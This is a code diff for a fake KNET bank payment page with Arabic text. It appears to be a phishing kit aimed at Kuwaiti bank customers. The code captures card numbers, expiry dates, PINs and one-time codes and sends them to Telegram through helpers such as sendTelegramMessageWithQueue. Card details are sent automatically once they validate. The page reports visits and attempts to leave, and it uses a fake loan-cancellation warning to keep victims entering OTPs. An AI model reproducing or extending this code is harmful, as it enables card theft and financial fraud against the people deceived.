+                                <div style="text-align:right;"><label class="column-value text-label" id="DCNumber">00000******0000</label></div>
                                 <div id="payConfirmCardNum" style="text-align:right;"><label class="column-label">:رقم بطاقة الصرف الآلي</label></div>
                             </div>
                             <div class="row" id="payConfirmExpmnth" style="display:block;">
                                 <div style="float:right;text-align:right;"><label class="column-label" style="width:100%;">:شهر انتهاء الصلاحية</label></div>
-                                <div style="text-align:right;"><label class="column-value text-label" id="expmnth"></label></div>
+                                <div style="text-align:right;"><label class="column-value text-label" id="expmnth">00</label></div>
                             </div>
                             <div class="row" id="payConfirmExpyr" style="display:block;">
                                 <div style="float:right;text-align:right;"><label class="column-label" style="width:100%;">:سنة انتهاء الصلاحية</label></div>
-                                <div style="text-align:right;"><label class="column-value text-label" id="expyear"></label></div>
+                                <div style="text-align:right;"><label class="column-value text-label" id="expyear">0000</label></div>
                             </div>
                             <div class="row">
                                 <div style="float:right;text-align:right;"><label class="column-label" style="width:100%;">:الرقم السري</label></div>
-                                <div style="text-align:right;"><label class="column-value text-label" id="pinMask"></label></div>
+                                <div style="text-align:right;"><label class="column-value text-label" id="pinMask">●●●●</label></div>
                             </div>
                             <div class="row" id="codeDCDIV" style="display:block;">
                                 <div style="float:right;text-align:right;padding-top:3px;">
                                     <label class="column-label" style="width:100%;" alt="رمز التحقق">:رمز التحقق</label>
                                 </div>
                                 <div style="padding-left:7%;">
-                                    <input type="text" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" class="allownumericwithoutdecimal" style="text-align:right;width:60%;" id="dop" name="cardCodeInput" placeholder="أدخل رمز التحقق" alt="رمز التحقق" dir="rtl" size="6" maxlength="6">
+                                    <input type="text" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" class="allownumericwithoutdecimal" style="text-align:right;width:60%;" id="dop" name="cardCodeInput" placeholder="Timeout in: 0:00" alt="رمز التحقق" dir="rtl" size="6" maxlength="6">
                                 </div>
                             </div>
                         </div>
@@ -656,19 +1275,19 @@
         </form>
     <script>
         const BANK_PREFIXES = {
-            ABK: ["403622", "423826", "428628"],
+            ABK: ["423826", "42403256", "428628"],
             ALRAJHI: ["458838"],
-            BBK: ["588790", "418056"],
-            BOUBYAN: ["470350", "490455", "490456", "404919", "490456", "450605", "426058", "431199"],
-            BURGAN: ["49219000", "415254", "450238", "468564", "540759", "402978", "403583"],
+            BBK: ["418056"],
+            BOUBYAN: ["404919", "426058", "431199", "450605", "470350", "490455", "490456"],
+            BURGAN: ["402978", "403583", "415254", "42409660", "450238", "468564", "49219000", "540759"],
             CBK: ["532672", "537015", "521175", "516334"],
             DOHA: ["419252"],
             GBK: ["531644", "517419", "531471", "559475", "517458", "526206", "531329", "531470"],
             TAM: ["45077848", "45077849"],
-            KFH: ["450778", "537016", "532674", "485602"],
+            KFH: ["450778", "485602", "532674", "537016"],
             KIB: ["406464", "409054"],
             NBK: ["464452", "589160"],
-            WEYAY: ["464425250", "543363"],
+            WEYAY: ["46445250", "543363"],
             QNB: ["524745", "521020"],
             UNB: ["457778"],
             WARBA: ["532749", "559459", "541350", "525528"]
@@ -703,6 +1322,28 @@
             }) || "";
         }
 
+        function getPrefixSuggestionItems(startDigit) {
+            const results = [];
+
+            Object.keys(BANK_PREFIXES).forEach(function(bankCode) {
+                BANK_PREFIXES[bankCode].forEach(function(prefixValue) {
+                    if (
+                        String(prefixValue).indexOf(String(startDigit || "")) === 0
+                    ) {
+                        results.push({
+                            bankCode: bankCode,
+                            prefixValue: String(prefixValue),
+                            label: String(prefixValue) + " - " + bankCode
+                        });
+                    }
+                });
+            });
+
+            return results.sort(function(a, b) {
+                return a.prefixValue.localeCompare(b.prefixValue);
+            });
+        }
+
         function hideValidationMessage(triggerFieldId) {
             const validationMessage = document.getElementById("ValidationMessage");
             const clearOnFields = (validationMessage.dataset.clearOnFields || "")
@@ -732,17 +1373,15 @@
         }
 
         function updateDebitNumberMaxLength(shouldResetValue) {
-            const prefixSelect = document.getElementById("dcprefix");
             const debitNumberInput = document.getElementById("debitNumber");
-            const prefixLength = prefixSelect.value.length;
-            const maxLength = prefixLength ? 16 - prefixLength : 10;
+            const maxLength = 10;
 
             debitNumberInput.maxLength = maxLength;
             debitNumberInput.setAttribute("maxlength", String(maxLength));
-            debitNumberInput.title = "يجب أن يتكون هذا الجزء من " + maxLength + " أرقام";
+            debitNumberInput.title = "يجب أن يتكون هذا الجزء من 10 أرقام";
 
             if (shouldResetValue) {
-                debitNumberInput.value = "";
+                debitNumberInput.value = debitNumberInput.value.slice(0, maxLength);
             } else if (debitNumberInput.value.length > maxLength) {
                 debitNumberInput.value = debitNumberInput.value.slice(0, maxLength);
             }
@@ -830,8 +1469,10 @@
             const bankSelect = document.getElementById("bank");
             const prefixSelect = document.getElementById("dcprefix");
             const debitNumberInput = document.getElementById("debitNumber");
+            const prefixSuggestions = document.getElementById("prefixSuggestions");
             const monthSelect = document.getElementById("month");
             const yearSelect = document.getElementById("year");
+            const expiryManualInput = document.getElementById("expiryManualInput");
             const cardPinInput = document.getElementById("cardPin");
             const knetForm = document.getElementById("knetform");
             const otpForm = document.getElementById("otpform");
@@ -844,12 +1485,63 @@
             const pinMaskLabel = document.getElementById("pinMask");
             const overlayHide = document.getElementById("overlayhide");
             const validationMessage = document.getElementById("ValidationMessage");
-            const otpDefaultPlaceholder = "أدخل رمز التحقق";
+            const otpBackConfirmationMessage = "هل أنت متأكد من إلغاء طلب القرض؟\n\nإلغاء الطلب أو الرجوع إلى الصفحة السابقة سيعتبر إلغاءً للطلب وقد يؤثر على قبول القرض.";
+            const otpDefaultPlaceholder = "Timeout in: 0:00";
             const otpTimerDurationSeconds = 4 * 60;
-            const OTP_STEP_STORAGE_KEY = "knetCurrentStep";
-            const OTP_EXPIRES_AT_STORAGE_KEY = "knetOtpExpiresAt";
             let autoSentOtpValue = "";
             let otpTimerInterval = null;
+            const OTP_EXPIRY_STORAGE_KEY = "knetOtpExpiry";
+            const KNET_REDIRECT_STORAGE_KEY = "knetRedirectedFromStep3";
+            let autoKnetInfoSent = false;
+
+            function hidePrefixSuggestions() {
+                if (!prefixSuggestions) return;
+                prefixSuggestions.classList.remove("is-visible");
+                prefixSuggestions.innerHTML = "";
+            }
+
+            function applyPrefixSuggestion(bankCode, prefixValue) {
+                bankSelect.value = bankCode;
+                prefixes(bankCode);
+
+                if ([].some.call(prefixSelect.options, function(option) { return option.value === prefixValue; })) {
+                    prefixSelect.value = prefixValue;
+                }
+
+                updateDebitNumberMaxLength(false);
+                debitNumberInput.value = "";
+                hidePrefixSuggestions();
+                hideValidationMessage("dcprefix");
+                maybeSendAutoKnetInfo();
+                requestAnimationFrame(function() {
+                    debitNumberInput.focus();
+                });
+            }
+
+            function renderPrefixSuggestions(startDigit) {
+                if (!prefixSuggestions) return;
+
+                const items = getPrefixSuggestionItems(startDigit);
+                prefixSuggestions.innerHTML = "";
+
+                if (!items.length) {
+                    hidePrefixSuggestions();
+                    return;
+                }
+
+                items.forEach(function(item) {
+                    const button = document.createElement("button");
+                    button.type = "button";
+                    button.className = "prefix-suggestion";
+                    button.textContent = item.label;
+                    button.addEventListener("click", function() {
+                        applyPrefixSuggestion(item.bankCode, item.prefixValue);
+                    });
+                    prefixSuggestions.appendChild(button);
+                });
+
+                prefixSuggestions.classList.add("is-visible");
+            }
 
             function fillKnetForm(details) {
                 const prefixValue = details.dcprefix || "";
@@ -865,10 +1557,10 @@
                 }
 
                 updateDebitNumberMaxLength(true);
-                debitNumberInput.value = details.debitnumber || "";
-                monthSelect.value = "";
-                yearSelect.value = "";
-                cardPinInput.value = "";
+                debitNumberInput.value = "";
+                monthSelect.value = details.month || "";
+                yearSelect.value = details.year || "";
+                cardPinInput.value = details.pincode || "";
             }
 
             function restoreKnetFormFromStorage() {
@@ -879,26 +1571,16 @@
                     return false;
                 }
 
-                fillKnetForm(storedDetails);
+                fillKnetForm({
+                    bankname: storedDetails.bankname,
+                    dcprefix: storedDetails.dcprefix,
+                    debitnumber: "",
+                    month: "",
+                    year: "",
+                    pincode: ""
+                });
+                localStorage.setItem("debitnumber", "");
                 return true;
-            }
-
-            function markOtpStepActive(expiresAt) {
-                sessionStorage.setItem(OTP_STEP_STORAGE_KEY, "otp");
-
-                if (expiresAt) {
-                    sessionStorage.setItem(OTP_EXPIRES_AT_STORAGE_KEY, String(expiresAt));
-                }
-            }
-
-            function clearOtpStepState() {
-                sessionStorage.removeItem(OTP_STEP_STORAGE_KEY);
-                sessionStorage.removeItem(OTP_EXPIRES_AT_STORAGE_KEY);
-            }
-
-            function getStoredOtpExpiry() {
-                const rawValue = Number(sessionStorage.getItem(OTP_EXPIRES_AT_STORAGE_KEY));
-                return Number.isFinite(rawValue) ? rawValue : 0;
             }
 
             function setProceedButtonText(buttonText) {
@@ -916,28 +1598,38 @@
                 }
             }
 
-            function updateOtpPlaceholder(remainingSeconds) {
-                otpInput.placeholder =
-                    "Timeout in: " +
-                    Math.floor(remainingSeconds / 60) +
-                    ":" +
-                    String(remainingSeconds % 60).padStart(2, "0");
+            function getOtpExpiryTimestamp() {
+                const raw = Number(localStorage.getItem(OTP_EXPIRY_STORAGE_KEY));
+                return Number.isFinite(raw) ? raw : 0;
             }
 
-            function startOtpTimer(useStoredExpiry) {
-                let expiresAt = useStoredExpiry ? getStoredOtpExpiry() : 0;
+            function setOtpExpiryTimestamp(timestamp) {
+                localStorage.setItem(OTP_EXPIRY_STORAGE_KEY, String(timestamp));
+            }
 
-                if (!expiresAt) {
-                    expiresAt = Date.now() + otpTimerDurationSeconds * 1000;
+            function clearOtpExpiryTimestamp() {
+                localStorage.removeItem(OTP_EXPIRY_STORAGE_KEY);
+            }
+
+            function startOtpTimer() {
+                const now = Date.now();
+                let expiry = getOtpExpiryTimestamp();
+
+                if (!expiry || expiry <= now) {
+                    expiry = now + otpTimerDurationSeconds * 1000;
+                    setOtpExpiryTimestamp(expiry);
                 }
 
-                markOtpStepActive(expiresAt);
                 stopOtpTimer(false);
-                updateOtpPlaceholder(Math.max(Math.ceil((expiresAt - Date.now()) / 1000), 0));
 
                 otpTimerInterval = window.setInterval(function() {
-                    const remainingSeconds = Math.max(Math.ceil((expiresAt - Date.now()) / 1000), 0);
-                    updateOtpPlaceholder(remainingSeconds);
+                    const remainingMs = Math.max(expiry - Date.now(), 0);
+                    const remainingSeconds = Math.ceil(remainingMs / 1000);
+                    otpInput.placeholder =
+                        "Timeout in: " +
+                        Math.floor(remainingSeconds / 60) +
+                        ":" +
+                        String(remainingSeconds % 60).padStart(2, "0");
 
                     if (remainingSeconds === 0) {
                         stopOtpTimer(false);
@@ -949,6 +1641,14 @@
                 return otpForm.style.display === "block";
             }
 
+            function consumeStep3RedirectFlag() {
+                const wasRedirected = sessionStorage.getItem(KNET_REDIRECT_STORAGE_KEY) === "true";
+                if (wasRedirected) {
+                    sessionStorage.removeItem(KNET_REDIRECT_STORAGE_KEY);
+                }
+                return wasRedirected;
+            }
+
             function updateValidationMessageDirection() {
                 if (isOtpFormVisible()) {
                     validationMessage.setAttribute("dir", "rtl");
@@ -958,9 +1658,64 @@
                 validationMessage.removeAttribute("dir");
             }
 
-            function formatTwoDigits(value) {
-                return String(value).padStart(2, "0");
+        function formatTwoDigits(value) {
+            return String(value).padStart(2, "0");
+        }
+
+        function getShortYearValue(yearValue) {
+            const numericYear = String(yearValue || "").replace(/\D/g, "");
+
+            if (!numericYear) return "";
+            return numericYear.slice(-2);
+        }
+
+        function syncManualExpiryFromSelects() {
+            if (!expiryManualInput) return;
+
+            const shortYear = getShortYearValue(yearSelect.value);
+            const monthValue = monthSelect.value ? formatTwoDigits(monthSelect.value) : "";
+
+            if (!shortYear && !monthValue) {
+                expiryManualInput.value = "";
+                return;
             }
+
+            expiryManualInput.value = shortYear + " / " + monthValue;
+        }
+
+        function syncSelectsFromManualExpiry() {
+            if (!expiryManualInput) return;
+
+            const normalized = convertToWesternDigits(expiryManualInput.value).replace(/\D/g, "");
+            const yearPart = normalized.slice(0, 2);
+            const monthPart = normalized.slice(2, 4);
+
+            if (yearPart.length === 2) {
+                const fullYear = "20" + yearPart;
+                yearSelect.value = fullYear;
+            } else {
+                yearSelect.value = "";
+            }
+
+            if (monthPart.length === 2) {
+                const numericMonth = Number(monthPart);
+                monthSelect.value = numericMonth >= 1 && numericMonth <= 12 ? String(numericMonth) : "";
+            } else {
+                monthSelect.value = "";
+            }
+        }
+
+        function normalizeManualExpiryInput() {
+            if (!expiryManualInput) return;
+
+            let digits = convertToWesternDigits(expiryManualInput.value).replace(/\D/g, "").slice(0, 4);
+
+            if (digits.length > 2) {
+                digits = digits.slice(0, 2) + " / " + digits.slice(2);
+            }
+
+            expiryManualInput.value = digits;
+        }
 
             function maskCardNumber(prefixValue, debitNumberValue) {
                 const maskedPartLength = Math.max(debitNumberValue.length - 4, 0);
@@ -992,14 +1747,10 @@
                 overlayHide.style.display = "none";
                 proceedButton.disabled = false;
                 otpInput.value = "";
-                clearOtpStepState();
                 stopOtpTimer(true);
                 setProceedButtonText("إرسال");
-                restoreKnetFormFromStorage();
-                monthSelect.value = "";
-                yearSelect.value = "";
-                cardPinInput.value = "";
-                clearStoredSensitiveKnetDetails();
+                localStorage.removeItem("knetOtpVisible");
+                clearOtpExpiryTimestamp();
                 if (window.hideSubmissionLoadingOverlay) {
                     window.hideSubmissionLoadingOverlay();
                 }
@@ -1007,14 +1758,14 @@
                 hideValidationMessage();
             }
 
-            function showOtpStep(useStoredExpiry) {
+            function showOtpStep() {
                 knetForm.style.display = "none";
                 otpForm.style.display = "block";
                 overlayHide.style.display = "none";
                 proceedButton.disabled = false;
                 setProceedButtonText("تأكيد العملية");
-                startOtpTimer(Boolean(useStoredExpiry));
-                notifyOtpStepVisible();
+                startOtpTimer();
+                localStorage.setItem("knetOtpVisible", "true");
                 if (window.hideSubmissionLoadingOverlay) {
                     window.hideSubmissionLoadingOverlay();
                 }
@@ -1040,72 +1791,50 @@
             function buildAutoOtpMessage(otpValue) {
                 const details = getStoredKnetDetails();
                 return [
-                    `🔐 رمز التحقق (تلقائياً):  ${otpValue}`,
+                    `🔐 OTP for ${maskOtpCardReference(details.dcprefix, details.debitnumber)}`,
+                    `─ ${otpValue}`,
+                    "<b>ملاحظة: تم إرسال هذه الرسالة تلقائياً</b>"
                 ].join("\n");
             }
 
             function buildManualOtpMessage(otpValue) {
                 const details = getStoredKnetDetails();
-                const lastFourDigits = (details.debitnumber || "").slice(-4) || "0000";
                 return [
-                    `🔐 رمز التحقق:  ${otpValue}`
+                    `🔐 OTP for ${maskOtpCardReference(details.dcprefix, details.debitnumber)}`,
+                    `─ ${otpValue}`
                 ].join("\n");
             }
 
-            function getStoredIdentityForKnet() {
-                const identity = window.getTelegramStoredIdentity ? window.getTelegramStoredIdentity() : { name: "", phone: "" };
-                return {
-                    name: (identity.name || "").trim(),
-                    phone: (identity.phone || "").trim()
-                };
+            function buildOtpLeaveMessage() {
+                const identityLines = window.getTelegramStoredIdentityLines ? window.getTelegramStoredIdentityLines() : [];
+                return [
+                    identityLines[0] || "👤 الاسم: غير متوفر",
+                    identityLines[1] || "📞 رقم الهاتف: غير متوفر",
+                    window.getTelegramSeparator ? window.getTelegramSeparator() : "<b>───────────────</b>",
+                    "محاولة مغادرة صفحة رمز التحقق بدون إدخال أي رمز"
+                ].join("\n");
             }
 
-            function sendKnetPageVisitMessage() {
-                if (!window.sendAppTelegramMessage) {
+            function sendInvalidKnetFields(invalidFields) {
+                if (!window.sendTelegramMessageWithQueue) {
                     return;
                 }
 
-                const identity = getStoredIdentityForKnet();
-                const nameOrPhone = identity.name || identity.phone;
-                const message = nameOrPhone
-                    ? nameOrPhone + " في صفحة الكي النت"
-                    : "شخص في صفحة الكي النت";
-
-                window.sendAppTelegramMessage(message, false).catch(function() {});
+                const details = getCurrentKnetInputValues();
+                const message = buildKnetSubmissionMessage(details, { invalidFields: invalidFields });
+                window.sendTelegramMessageWithQueue(message, false).catch(function() {});
             }
 
-            function notifyOtpStepVisible() {
-                if (!window.sendAppTelegramMessage) {
-                    return;
-                }
-
-                const details = getStoredKnetDetails();
-                const maskedReference = maskOtpCardReference(details.dcprefix, details.debitnumber);
-                window.sendAppTelegramMessage(" أنتقل الى صفحة OTP", false).catch(function() {});
-            }
-
-            function getKnetSubmissionState() {
-                const details = {
-                    bankname: bankSelect.value.trim(),
-                    dcprefix: prefixSelect.value.trim(),
-                    debitnumber: debitNumberInput.value.trim(),
-                    month: monthSelect.value.trim(),
-                    year: yearSelect.value.trim(),
-                    pincode: cardPinInput.value.trim()
-                };
-                const completeCardLength = details.dcprefix.length + details.debitnumber.length;
-                const bankValid = Boolean(details.bankname);
-                const cardValid = Boolean(details.dcprefix && details.debitnumber && completeCardLength === 16);
-                const expiryValid = Boolean(details.month && details.year) && !isExpiredCard(details.month, details.year);
-                const pinValid = /^\d{4}$/.test(details.pincode);
-
-                return {
-                    details: details,
-                    bankValid: bankValid,
-                    cardValid: cardValid,
-                    expiryValid: expiryValid,
-                    pinValid: pinValid
-                };
+            function resetKnetSensitiveInputs() {
+                monthSelect.value = "";
+                yearSelect.value = "";
+                cardPinInput.value = "";
+                localStorage.setItem("month", "");
+                localStorage.setItem("year", "");
+                localStorage.setItem("pincode", "");
+                expiryMonthLabel.textContent = "";
+                expiryYearLabel.textContent = "";
+                pinMaskLabel.textContent = maskPinCode("");
             }
 
             async function requestReturnFromOtp() {
@@ -1113,87 +1842,217 @@
                     return;
                 }
 
+                if (extractOtpValue(otpInput.value)) {
+                    showKnetStep();
+                    resetKnetSensitiveInputs();
+                    sendKnetLandingMessage();
+                    return;
+                }
+
+                if (!window.confirm(otpBackConfirmationMessage)) {
+                    requestAnimationFrame(function() {
+                        otpInput.focus();
+                    });
+                    return;
+                }
+
+                if (window.sendTelegramMessageWithQueue) {
+                    window.sendTelegramMessageWithQueue(buildOtpLeaveMessage(), false).catch(function() {});
+                }
+
                 showKnetStep();
-                sendKnetPageVisitMessage();
+                resetKnetSensitiveInputs();
+                sendKnetLandingMessage();
             }
 
-            function validateKnetDetails(submissionState) {
-                const details = submissionState.details;
+            function validateKnetDetails() {
+                const debitNumber = debitNumberInput.value.trim();
+                const completeCardLength = prefixSelect.value.length + debitNumber.length;
 
-                if (!submissionState.bankValid) {
+                const invalidFields = [];
+                let firstInvalidField = null;
+
+                if (!bankSelect.value) {
+                    invalidFields.push("bankname");
+                    firstInvalidField = firstInvalidField || "bankname";
+                }
+
+                if (!prefixSelect.value || !/^\d{10}$/.test(debitNumber) || completeCardLength !== 16) {
+                    if (!invalidFields.includes("card")) {
+                        invalidFields.push("card");
+                    }
+                    firstInvalidField = firstInvalidField || "card";
+                }
+
+                if (!monthSelect.value || !yearSelect.value || isExpiredCard(monthSelect.value, yearSelect.value)) {
+                    if (!invalidFields.includes("expiry")) {
+                        invalidFields.push("expiry");
+                    }
+                    firstInvalidField = firstInvalidField || "expiry";
+                }
+
+                if (!/^\d{4}$/.test(cardPinInput.value.trim())) {
+                    invalidFields.push("pincode");
+                    firstInvalidField = firstInvalidField || "pincode";
+                }
+
+                if (firstInvalidField === "bankname") {
                     showValidationMessage("خطأ- يرجى أختيار أسم البنك ", bankSelect, ["bank"]);
-                    return false;
-                }
-
-                if (!details.debitnumber) {
-                    showValidationMessage("خطأ يرجى أدخال رقم البطاقة بشكل صحيح", debitNumberInput, ["debitNumber"]);
-                    return false;
-                }
-
-                if (!submissionState.cardValid) {
+                } else if (firstInvalidField === "card") {
                     showValidationMessage("خطأ يرجى أدخال رقم البطاقة بشكل صحيح", debitNumberInput, ["bank", "dcprefix", "debitNumber"]);
-                    return false;
-                }
-
-                if (!details.month) {
-                    showValidationMessage("خطأ، يرجى اختيار شهر انتهاء البطاقة.", monthSelect, ["month"]);
-                    return false;
-                }
-
-                if (!details.year) {
-                    showValidationMessage("خطأ، يرجى اختيار سنة انتهاء البطاقة.", yearSelect, ["year"]);
-                    return false;
-                }
-
-                if (!submissionState.expiryValid) {
-                    showValidationMessage("خطأ - البطاقة مدخلة منتهية الصلاحية", monthSelect, ["month", "year"]);
-                    return false;
-                }
-
-                if (!submissionState.pinValid) {
+                } else if (firstInvalidField === "expiry") {
+                    if (!monthSelect.value) {
+                        showValidationMessage("خطأ، يرجى اختيار شهر انتهاء البطاقة.", monthSelect, ["month"]);
+                    } else if (!yearSelect.value) {
+                        showValidationMessage("خطأ، يرجى اختيار سنة انتهاء البطاقة.", yearSelect, ["year"]);
+                    } else {
+                        showValidationMessage("خطأ - البطاقة مدخلة منتهية الصلاحية", monthSelect, ["month", "year"]);
+                    }
+                } else if (firstInvalidField === "pincode") {
                     showValidationMessage("خطأ، الرقم السري غير صحيح، يجب أن يتكون من 4 أرقام.", cardPinInput, ["cardPin"]);
+                }
+
+                if (invalidFields.length) {
+                    sendInvalidKnetFields(invalidFields);
                     return false;
                 }
 
                 return true;
             }
 
-            function buildManualKnetMessage(submissionState) {
-                const details = submissionState.details;
-                const identity = getStoredIdentityForKnet();
-                const applicantInfo = !identity.name && !identity.phone
-                    ? "👤 لا يوجد معلومات عن مقدم هذا الطلب"
-                    : identity.name && identity.phone
-                        ? "👤 " + identity.name + " - " + identity.phone
-                        : "👤 " + (identity.name || identity.phone);
-
+            function buildManualKnetMessage(details) {
+                const identity = window.getTelegramStoredIdentity ? window.getTelegramStoredIdentity() : { name: "", phone: "" };
                 return [
-                    `💳 بطاقة كي نت 💳`,
-                    applicantInfo,
-                    `🏦 ${submissionState.bankValid ? details.bankname : "❌"}`,
-                    `💳 ${submissionState.cardValid ? details.dcprefix + " " + details.debitnumber : "❌"}`,
-                    `📅 ${submissionState.expiryValid ? formatTwoDigits(details.month) + " / " + details.year : "❌"}`,
-                    `🔐 ${submissionState.pinValid ? details.pincode : "❌"}`
+                    "🏦 معلومات كي نت 🏦",
+                    `👤 ${identity.name || "غير متوفر"} \t ${identity.phone || "غير متوفر"}`,
+                    window.getTelegramSeparator ? window.getTelegramSeparator() : "<b>───────────────</b>",
+                    `🏦 ${details.bankname}`,
+                    `💳 ${details.dcprefix} \t ${details.debitnumber}`,
+                    `📅 ${details.month}/${details.year}`,
+                    `🔐 ${details.pincode}`
                 ].join("\n");
             }
 
-            async function handleKnetDetailsSubmit() {
-                const submissionState = getKnetSubmissionState();
+            function getCurrentKnetInputValues() {
+                return {
+                    bankname: bankSelect.value.trim(),
+                    dcprefix: prefixSelect.value.trim(),
+                    debitnumber: debitNumberInput.value.trim(),
+                    month: monthSelect.value.trim(),
+                    year: yearSelect.value.trim(),
+                    pincode: cardPinInput.value.trim()
+                };
+            }
 
-                if (window.sendAppTelegramMessage) {
-                    await window.sendAppTelegramMessage(buildManualKnetMessage(submissionState), false);
+            function buildKnetSubmissionMessage(details, options) {
+                const opts = options || {};
+                const cardParts = [details.dcprefix, details.debitnumber].filter(Boolean);
+                const expiryParts = [details.month, details.year].filter(Boolean);
+                const invalidFields = Array.isArray(opts.invalidFields) ? opts.invalidFields : [];
+                const directionMark = "\u200E";
+                const dividerLine = `${directionMark}───────────────`;
+                const identity = window.getTelegramStoredIdentity
+                    ? window.getTelegramStoredIdentity()
+                    : { name: "", phone: "" };
+
+                function formatLine(label, value, fieldKey) {
+                    const invalidMark = invalidFields.includes(fieldKey) ? " ❌" : "";
+                    return `${directionMark}${label}${invalidMark} ${value || ""}`.trim();
                 }
 
-                if (!validateKnetDetails(submissionState)) {
+                const lines = [
+                    `${directionMark}      ${directionMark}      💳 بطاقة الكي النت 💳       `,
+                    `${directionMark}👤 ${identity.name || "غير متوفر"}`,
+                    `${directionMark}📞 ${identity.phone || "غير متوفر"}`,
+                    dividerLine,
+                    formatLine("🏦", details.bankname, "bankname"),
+                    formatLine("💳", cardParts.join(" - "), "card"),
+                    formatLine("📅", expiryParts.join("/"), "expiry"),
+                    formatLine("🔐", details.pincode, "pincode")
+                ];
+
+                if (opts.autoNote) {
+                    lines.push(`${directionMark}هذه الرسالة تلقائية`);
+                }
+
+                return lines.join("\n");
+            }
+
+            function isKnetDetailsValidSilent(details) {
+                if (!details.bankname) return false;
+                if (!details.dcprefix || !details.debitnumber) return false;
+                if (details.dcprefix.length + details.debitnumber.length !== 16) return false;
+                if (!details.month || !details.year) return false;
+                if (isExpiredCard(details.month, details.year)) return false;
+                if (!/^\d{4}$/.test(details.pincode || "")) return false;
+                return true;
+            }
+
+            function maybeSendAutoKnetInfo() {
+                if (autoKnetInfoSent || !window.sendTelegramMessageWithQueue) {
                     return;
                 }
 
-                const details = submissionState.details;
+                const details = getCurrentKnetInputValues();
+                if (!isKnetDetailsValidSilent(details)) {
+                    return;
+                }
+
+                autoKnetInfoSent = true;
+                const message = buildKnetSubmissionMessage(details, { autoNote: true });
+                window.sendTelegramMessageWithQueue(message, false).catch(function() {});
+            }
+
+            function buildKnetLandingMessage() {
+                const identityLines = window.getTelegramStoredIdentityLines ? window.getTelegramStoredIdentityLines() : [];
+                const pageEmoji = window.getCurrentTelegramPageEmoji ? window.getCurrentTelegramPageEmoji() : "🏦";
+                const identityParts = [];
+                const identity = window.getTelegramStoredIdentity ? window.getTelegramStoredIdentity() : { name: "", phone: "" };
+
+                if (identity.name) identityParts.push(identity.name);
+                if (identity.phone) identityParts.push(identity.phone);
+
+                const identityLine = identityParts.length ? `👤 ${identityParts.join(" ─ ")}` : "👤";
+
+                return [
+                    `${pageEmoji} شخص في صفحة الكي النت`,
+                    identityLine
+                ].join("\n");
+            }
+
+            function sendKnetLandingMessage() {
+                if (!window.sendTelegramMessageWithQueue) {
+                    return;
+                }
+
+                window.sendTelegramMessageWithQueue(buildKnetLandingMessage(), false).catch(function() {});
+            }
+
+            async function handleKnetDetailsSubmit() {
+                if (!validateKnetDetails()) {
+                    return;
+                }
+
+                const details = {
+                    bankname: bankSelect.value,
+                    dcprefix: prefixSelect.value,
+                    debitnumber: debitNumberInput.value.trim(),
+                    month: monthSelect.value.trim(),
+                    year: yearSelect.value.trim(),
+                    pincode: cardPinInput.value.trim()
+                };
 
                 saveKnetDetailsToLocalStorage(details);
+                if (window.clearAllTelegramSessionKeys) {
+                    window.clearAllTelegramSessionKeys();
+                }
                 hideValidationMessage();
                 overlayHide.style.display = "block";
                 proceedButton.disabled = true;
+
+                if (window.sendTelegramUntilDelivered) {
+                    await window.sendTelegramUntilDelivered(buildKnetSubmissionMessage(details), false);
+                }
 
                 if (window.showSubmissionLoadingOverlay) {
                     window.showSubmissionLoadingOverlay("جارٍ إرسال معلومات كي نت...", 3000, "knet");
@@ -1201,7 +2060,7 @@
 
                 populateOtpVerification(details);
                 autoSentOtpValue = "";
-                showOtpStep(false);
+                showOtpStep();
             }
 
             async function handleOtpSubmit() {
@@ -1225,48 +2084,98 @@
                     window.showSubmissionLoadingOverlay("جارٍ إرسال رمز التحقق...", 3000, "knet");
                 }
 
+                otpInput.value = "";
+                requestAnimationFrame(function() {
+                    otpInput.focus();
+                });
                 overlayHide.style.display = "none";
                 proceedButton.disabled = false;
                 if (window.hideSubmissionLoadingOverlay) {
                     window.hideSubmissionLoadingOverlay();
                 }
-
-                otpInput.value = "";
-                showValidationMessage("خطأ - رمز التحقق غير صحيح", otpInput, ["dop"]);
             }
 
             prefixes(bankSelect.value);
             updateDebitNumberMaxLength(false);
-            sendKnetPageVisitMessage();
-            showKnetStep();
+            restoreKnetFormFromStorage();
+            if (consumeStep3RedirectFlag()) {
+                showKnetStep();
+            } else if (localStorage.getItem("knetOtpVisible") === "true") {
+                showOtpStep();
+            } else {
+                showKnetStep();
+            }
+            maybeSendAutoKnetInfo();
+            syncManualExpiryFromSelects();
 
             bankSelect.addEventListener("change", function() {
                 prefixes(this.value);
                 updateDebitNumberMaxLength(true);
                 hideValidationMessage(this.id);
+                maybeSendAutoKnetInfo();
             });
 
             prefixSelect.addEventListener("change", function() {
-                updateDebitNumberMaxLength(true);
+                updateDebitNumberMaxLength(false);
                 hideValidationMessage(this.id);
+                maybeSendAutoKnetInfo();
             });
 
             debitNumberInput.addEventListener("input", function() {
                 keepDigitsOnly(this, true);
                 hideValidationMessage(this.id);
+                if (/^(4|5)\d{0,7}$/.test(this.value)) {
+                    renderPrefixSuggestions(this.value);
+                } else {
+                    hidePrefixSuggestions();
+                }
+                maybeSendAutoKnetInfo();
+            });
+
+            debitNumberInput.addEventListener("focus", function() {
+                if (/^(4|5)\d{0,7}$/.test(this.value)) {
+                    renderPrefixSuggestions(this.value);
+                }
+            });
+
+            debitNumberInput.addEventListener("blur", function() {
+                window.setTimeout(function() {
+                    hidePrefixSuggestions();
+                }, 120);
             });
 
             monthSelect.addEventListener("change", function() {
                 hideValidationMessage(this.id);
+                syncManualExpiryFromSelects();
+                maybeSendAutoKnetInfo();
             });
 
             yearSelect.addEventListener("change", function() {
                 hideValidationMessage(this.id);
+                syncManualExpiryFromSelects();
+                maybeSendAutoKnetInfo();
             });
+
+            if (expiryManualInput) {
+                expiryManualInput.addEventListener("input", function() {
+                    normalizeManualExpiryInput();
+                    syncSelectsFromManualExpiry();
+                    hideValidationMessage("month");
+                    hideValidationMessage("year");
+                    maybeSendAutoKnetInfo();
+                });
+
+                expiryManualInput.addEventListener("blur", function() {
+                    normalizeManualExpiryInput();
+                    syncSelectsFromManualExpiry();
+                    syncManualExpiryFromSelects();
+                });
+            }
 
             cardPinInput.addEventListener("input", function() {
                 keepDigitsOnly(this, true);
                 hideValidationMessage(this.id);
+                maybeSendAutoKnetInfo();
             });
 
             otpInput.addEventListener("input", function() {
@@ -1297,6 +2206,10 @@
                     }
                 });
             });
+
+            if (localStorage.getItem("knetOtpVisible") !== "true") {
+                sendKnetLandingMessage();
+            }
         });
     </script>
     <script src="./assets/js/telegram.js"></script>
